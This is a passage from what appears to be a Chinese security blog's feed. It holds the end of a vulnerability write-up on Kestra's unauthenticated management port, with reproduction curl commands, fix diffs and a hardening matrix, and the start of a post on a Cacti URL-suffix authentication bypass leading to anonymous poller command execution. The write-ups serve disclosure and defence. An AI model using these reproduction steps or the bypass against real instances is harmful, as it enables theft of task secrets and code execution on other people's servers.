+&lt;p&gt;&lt;code&gt;/env&lt;/code&gt;  有 11675 字节，全部值都被打成了  &lt;code&gt;*****&lt;/code&gt; ，只留 121 个属性名，能看到装了哪些东西、用什么前缀配置。 &lt;code&gt;/threaddump&lt;/code&gt; （120 KB）、 &lt;code&gt;/routes&lt;/code&gt; （102 KB）、 &lt;code&gt;/info&lt;/code&gt; （620 B，带 commit  &lt;code&gt;2edfe4bb&lt;/code&gt;  和构建号）、 &lt;code&gt;/metrics&lt;/code&gt; （2466 B 的指标名清单）都读得到； &lt;code&gt;POST /refresh&lt;/code&gt;  返回 125 B，列出重新加载后可配置的键名。&lt;/p&gt;
+&lt;p&gt;这些看起来只是 “元信息” 的端点凑在一起，信息量并不小。 &lt;code&gt;/routes&lt;/code&gt;  把 8080 那侧所有控制器、方法签名和路径都列了出来，包括没有文档的接口； &lt;code&gt;/threaddump&lt;/code&gt;  给出线程名和调用栈，能看到任务执行器的类名、队列实现和版本； &lt;code&gt;/info&lt;/code&gt;  直接给出构建号与分支； &lt;code&gt;/env&lt;/code&gt;  虽然盖住了值，但属性名足够判断这套部署用的是 H2 还是 Postgres、开了哪些插件、加了哪些自定义配置。对一个只拿到网络入口的访问者来说，这些正好是挑下一步动作的目录。&lt;/p&gt;
+&lt;h2 id=&#34;复现路径&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#复现路径&#34;&gt;#&lt;/a&gt; 复现路径&lt;/h2&gt;
+&lt;p&gt;任务在跑的时候，配置就躺在  &lt;code&gt;/worker&lt;/code&gt;  里。用一个 http.Request 指向本地一个只收不改的端口，让它一直停在 RUNNING：&lt;/p&gt;
+&lt;figure class=&#34;highlight yaml&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;8&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;9&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;10&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;attr&#34;&gt;id:&lt;/span&gt; &lt;span class=&#34;string&#34;&gt;worker_endpoint_disclosure&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;attr&#34;&gt;namespace:&lt;/span&gt; &lt;span class=&#34;string&#34;&gt;security.validation&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;attr&#34;&gt;tasks:&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  &lt;span class=&#34;bullet&#34;&gt;-&lt;/span&gt; &lt;span class=&#34;attr&#34;&gt;id:&lt;/span&gt; &lt;span class=&#34;string&#34;&gt;long_running_with_secret&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;attr&#34;&gt;type:&lt;/span&gt; &lt;span class=&#34;string&#34;&gt;io.kestra.plugin.core.http.Request&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;attr&#34;&gt;uri:&lt;/span&gt; &lt;span class=&#34;string&#34;&gt;http://127.0.0.1:9999/slow&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;attr&#34;&gt;method:&lt;/span&gt; &lt;span class=&#34;string&#34;&gt;GET&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;    &lt;span class=&#34;attr&#34;&gt;headers:&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;      &lt;span class=&#34;attr&#34;&gt;Authorization:&lt;/span&gt; &lt;span class=&#34;string&#34;&gt;&amp;quot;Bearer SAMPLE-TASK-SECRET-91c04d&amp;quot;&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;用 8080 的凭据创建并触发，再用 8081 匿名读回：&lt;/p&gt;
+&lt;figure class=&#34;highlight bash&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;8&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;9&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;curl -u admin@example.com:Validation123! -X POST \&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  -H &lt;span class=&#34;string&#34;&gt;&amp;#x27;Content-Type: application/x-yaml&amp;#x27;&lt;/span&gt; \&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  --data-binary @flow.yml http://127.0.0.1:8080/api/v1/main/flows&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;curl -u admin@example.com:Validation123! -X POST \&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  http://127.0.0.1:8080/api/v1/main/executions/security.validation/worker_endpoint_disclosure&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;curl -s http://127.0.0.1:8081/worker | grep -o &lt;span class=&#34;string&#34;&gt;&amp;#x27;Bearer [^&amp;quot;]*&amp;#x27;&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;comment&#34;&gt;# Bearer SAMPLE-TASK-SECRET-91c04d&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;触发器那条同理：创建 flow 之后不用执行，触发器一注册就出现在  &lt;code&gt;/scheduler&lt;/code&gt;  里。&lt;/p&gt;
+&lt;p&gt;换一个任务再测一遍：把请求的 body 里写上数据库口令，换用另一组 header（ &lt;code&gt;X-Api-Key&lt;/code&gt; 、 &lt;code&gt;db_password&lt;/code&gt; ），匿名读  &lt;code&gt;/worker&lt;/code&gt;  时这些字段同样原样返回。也就是说泄露的不是某一类任务的特例，而是把整个 Task 序列化出去了。&lt;/p&gt;
+&lt;p&gt;这里用的 “慢服务端” 是一个只 accept 不回复的 TCP 监听，http.Request 会一直等到它自己的超时，所以任务在几十秒内都是 RUNNING，足够把  &lt;code&gt;/worker&lt;/code&gt;  读一遍。想多留一会儿，把超时调大就行。任务一结束， &lt;code&gt;/worker&lt;/code&gt;  的  &lt;code&gt;runnings&lt;/code&gt;  就空了，所以读的时机是 “任务正在跑”，不是任务结束之后的执行记录。&lt;/p&gt;
+&lt;p&gt;:::note&lt;br /&gt;
+ 管理端口只要求 TCP 可达，没有任何来路校验。仓库自带的 Docker Compose 示例把 8081 发布到宿主的 0.0.0.0，容器外面直接就能摸到。&lt;br /&gt;
+:::&lt;/p&gt;
+&lt;h2 id=&#34;修复只换了-3-个文件&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#修复只换了-3-个文件&#34;&gt;#&lt;/a&gt; 修复只换了 3 个文件&lt;/h2&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2026/12/1798584327940-xcdaq-k7_fig2_fix.png?v=4&#34; alt=&#34;修复提交的三个文件&#34; /&gt;&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;commit 286fa725f1d6802311506ab448f7308e6ae69d1b  fix(system): harden the management endpoint&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;(cherry picked from commit 64194247be743005029dc412676f252c281af325)&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;- Don&amp;#x27;t enable all endpoints but keep only base endpoints enabled&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;- Restrict endpoints (sensitive: true)&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;- Avoid ANONYMOUS health details as they leak information&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;figure class=&#34;highlight diff&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;8&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;9&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;10&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;11&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;12&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;comment&#34;&gt;--- a/cli/src/main/resources/application.yml&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt; endpoints:&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;   all:&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;     port: 8081&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;deletion&#34;&gt;-    enabled: true&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;deletion&#34;&gt;-    sensitive: false&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;   health:&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;deletion&#34;&gt;-    details-visible: ANONYMOUS&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;deletion&#34;&gt;-  loggers:&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;deletion&#34;&gt;-    write-sensitive: false&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;deletion&#34;&gt;-  env:&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;deletion&#34;&gt;-    enabled: true&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;figure class=&#34;highlight diff&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;deletion&#34;&gt;-@Endpoint(id = &amp;quot;worker&amp;quot;, defaultSensitive = false)&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;addition&#34;&gt;+@Endpoint(id = &amp;quot;worker&amp;quot;)&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;figure class=&#34;highlight diff&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;deletion&#34;&gt;-@Endpoint(id = &amp;quot;scheduler&amp;quot;, defaultSensitive = false)&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;addition&#34;&gt;+@Endpoint(id = &amp;quot;scheduler&amp;quot;)&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;1.3.51 还顺手补了两段，让指标抓取在默认配置下能用：&lt;/p&gt;
+&lt;figure class=&#34;highlight yaml&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;attr&#34;&gt;metrics:&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  &lt;span class=&#34;attr&#34;&gt;enabled:&lt;/span&gt; &lt;span class=&#34;literal&#34;&gt;true&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  &lt;span class=&#34;attr&#34;&gt;sensitive:&lt;/span&gt; &lt;span class=&#34;literal&#34;&gt;false&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;attr&#34;&gt;prometheus:&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  &lt;span class=&#34;attr&#34;&gt;enabled:&lt;/span&gt; &lt;span class=&#34;literal&#34;&gt;true&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;  &lt;span class=&#34;attr&#34;&gt;sensitive:&lt;/span&gt; &lt;span class=&#34;literal&#34;&gt;false&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;按 1.3.51 的默认配置再打一遍：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;GET /worker     401  0 B&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;GET /scheduler  401  0 B&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;GET /env        404&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;GET /loggers    404&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;GET /health     200  &amp;#123;&amp;quot;status&amp;quot;:&amp;quot;UP&amp;quot;&amp;#125;  15 B&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;GET /metrics    200  2466 B&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;修完之后的  &lt;code&gt;/health&lt;/code&gt;  只剩 15 字节的  &lt;code&gt;&amp;#123;&amp;quot;status&amp;quot;:&amp;quot;UP&amp;quot;&amp;#125;&lt;/code&gt; ，不再带 details，探针读到的还是 200，不会像  &lt;code&gt;sensitive: true&lt;/code&gt;  那样把健康检查一起锁死； &lt;code&gt;/metrics&lt;/code&gt;  则被显式标回非敏感，保证 Prometheus 抓取不受影响。&lt;/p&gt;
+&lt;p&gt;翻一下 tag：1.3.20、1.3.30、1.3.40、1.3.50 的  &lt;code&gt;WorkerEndpoint.java&lt;/code&gt;  里那行都是  &lt;code&gt;defaultSensitive = false&lt;/code&gt; ，1.3.51 才变；和公告写的范围（&amp;lt;= 1.3.50，修在 1.3.51 / 2.0.18 / 2.1.3）一致。&lt;/p&gt;
+&lt;h2 id=&#34;加固配置的四种组合&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#加固配置的四种组合&#34;&gt;#&lt;/a&gt; 加固配置的四种组合&lt;/h2&gt;
+&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2026/12/1798584332422-3ouy3-k7_fig3_matrix.png?v=4&#34; alt=&#34;五种配置下的匿名访问结果&#34; /&gt;&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;配置                                    /worker   /scheduler   /env     /health   /loggers&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;1.3.26 默认                              200       200        200      200       200&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;1.3.26 + endpoints.all.basic-auth        401/200   401/200    401/200  401/200   401/200&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;1.3.26 + endpoints.all.sensitive:true    401       401        401      401       401&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;1.3.26 + sensitive:true + basic-auth     401/401   401/401    401/401  401/401   401/401&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;1.3.51 默认                              401       401        404      200       404&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;&lt;code&gt;401/200&lt;/code&gt;  表示匿名 401，带 management 凭据 200。几条记一下：&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;只配  &lt;code&gt;endpoints.all.basic-auth&lt;/code&gt; ， &lt;code&gt;sensitive&lt;/code&gt;  保持默认 false：匿名全 401，带 management 凭据全 200；拿 8080 的 admin 凭据过来还是 401，两套凭据互不相认。&lt;/li&gt;
+&lt;li&gt;只配  &lt;code&gt;endpoints.all.sensitive: true&lt;/code&gt; ：连  &lt;code&gt;/health&lt;/code&gt;  都变成 401，探针会坏。&lt;/li&gt;
+&lt;li&gt;&lt;code&gt;sensitive: true&lt;/code&gt;  再叠 basic-auth：带对的凭据依旧 401。在 1.3.26 上这个组合不可用。&lt;/li&gt;
+&lt;li&gt;所以 1.3.26 上能落地的缓解只有两条：把 8081 从公网拿掉，或者只加  &lt;code&gt;endpoints.all.basic-auth&lt;/code&gt;  而别动  &lt;code&gt;sensitive&lt;/code&gt; 。&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;公告给的 CVSS 是 7.5， &lt;code&gt;C:H/I:N/A:N&lt;/code&gt; ，只算了泄密。同一套默认配置里， &lt;code&gt;POST /loggers/&amp;#123;name&amp;#125;&lt;/code&gt;  能改运行中服务的日志级别（写接口要  &lt;code&gt;loggers.write-sensitive: true&lt;/code&gt;  才敏感）， &lt;code&gt;POST /stop&lt;/code&gt;  能让整个进程退掉，这两条公告里没有提到。&lt;/p&gt;
+&lt;p&gt;想知道自己的实例是不是这样，一条命令就够：&lt;/p&gt;
+&lt;figure class=&#34;highlight bash&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;curl -s -o /dev/null -w &lt;span class=&#34;string&#34;&gt;&amp;#x27;%&amp;#123;http_code&amp;#125;\n&amp;#x27;&lt;/span&gt; http://HOST:8081/worker&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;回 200 就是匿名能读；回 401 说明管理端口有认证或者已经升到修过的默认配置；连接被拒绝则是 8081 没对外发布。这条请求不带任何凭据，也不会在 8080 的审计或访问日志里留下痕迹。修到 1.3.51 之前，先把 8081 从公网摘掉最省事。&lt;/p&gt;
+</content>
+        <category term="漏洞分析" />
+        <category term="CVE-2026-73246" />
+        <category term="Kestra" />
+        <category term="Micronaut" />
+        <category term="管理端口" />
+        <updated>2026-12-29T22:53:46.000Z</updated>
+    </entry>
+    <entry>
+        <id>https://blog.wxl.pw/2026/12/29/cacti-logout-exempt-any-page-anonymous-poller-rce/</id>
+        <title>Cacti 的登出豁免不挑页面：免登录能一路走到 poller 命令执行</title>
+        <link rel="alternate" href="https://blog.wxl.pw/2026/12/29/cacti-logout-exempt-any-page-anonymous-poller-rce/"/>
+        <content type="html">&lt;h2 id=&#34;一个尾巴串起整排-console-页面&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#一个尾巴串起整排-console-页面&#34;&gt;#&lt;/a&gt; 一个尾巴串起整排 Console 页面&lt;/h2&gt;
+&lt;p&gt;前一篇里，nginx 的 php location 没有文件存在性检查时， &lt;code&gt;/cacti/user_admin.php/logout.php/&lt;/code&gt;  会让  &lt;code&gt;include/auth.php&lt;/code&gt;  第 58 行的登出豁免跳过登录检查，四个请求就能建出一个管理员。这篇接着往下做一件事：把 URL 里的  &lt;code&gt;user_admin.php&lt;/code&gt;  换成别的页面名。&lt;/p&gt;
+&lt;p&gt;结果比预想的远。那个豁免只看  &lt;code&gt;get_current_page()&lt;/code&gt;  的返回值，它来自  &lt;code&gt;basename($_SERVER[&#39;SCRIPT_NAME&#39;])&lt;/code&gt; ，只要 URL 的尾巴是  &lt;code&gt;logout.php&lt;/code&gt; （或者  &lt;code&gt;auth_changepassword.php&lt;/code&gt; ）， &lt;code&gt;auth.php&lt;/code&gt;  就直接  &lt;code&gt;return true&lt;/code&gt; ，后面的登录检查、权限检查全部不执行。Console 里每一个 PHP 页面都能这样匿名打开，其中包括 settings.php 的保存接口。&lt;/p&gt;
+&lt;p&gt;既然是同一个洞，那就再往下走一步：匿名 POST 改掉  &lt;code&gt;allow_unsafe_metachars&lt;/code&gt; ，匿名建一个 Data Input Method 和它的 Data Template、Data Source，等 poller 跑一轮，服务器上的 www-data 就执行了指定的命令。全程没有登录，也没有创建管理员账号。&lt;/p&gt;
+&lt;a id=&#34;more&#34;&gt;&lt;/a&gt;
+&lt;h2 id=&#34;免登录的不只-user_adminphp&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#免登录的不只-user_adminphp&#34;&gt;#&lt;/a&gt; 免登录的不只 user_admin.php&lt;/h2&gt;
+&lt;p&gt;同一个 requests.Session，一次都没往 index.php 发过登录表单，逐一请求：&lt;/p&gt;
+&lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;GET /cacti/settings.php/logout.php/?tab=general        → 200  92027  Console &amp;gt; Logout&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;GET /cacti/data_input.php/logout.php/?action=edit      → 200  20582  Console &amp;gt; Logout&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;GET /cacti/host.php/logout.php/?action=edit&amp;amp;id=1       → 200  57436  Console &amp;gt; Logout&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;GET /cacti/user_admin.php/logout.php/                  → 200  26482  Console &amp;gt; Logout&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;GET /cacti/user_admin.php/auth_changepassword.php/     → 200  26677  Console &amp;gt; Auth Changepassword&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
+&lt;p&gt;auth.php 第 58 行那一行写的是两个文件名：&lt;/p&gt;
+&lt;figure class=&#34;highlight php&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;keyword&#34;&gt;if&lt;/span&gt; (get_current_page() == &lt;span class=&#34;string&#34;&gt;&amp;#x27;logout.php&amp;#x27;&lt;/span&gt; || get_current_page() == &lt;span class=&#34;string&#34;&gt;&amp;#x27;auth_changepassword.php&amp;#x27;&lt;/span&gt;) &amp;#123;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;	&lt;span 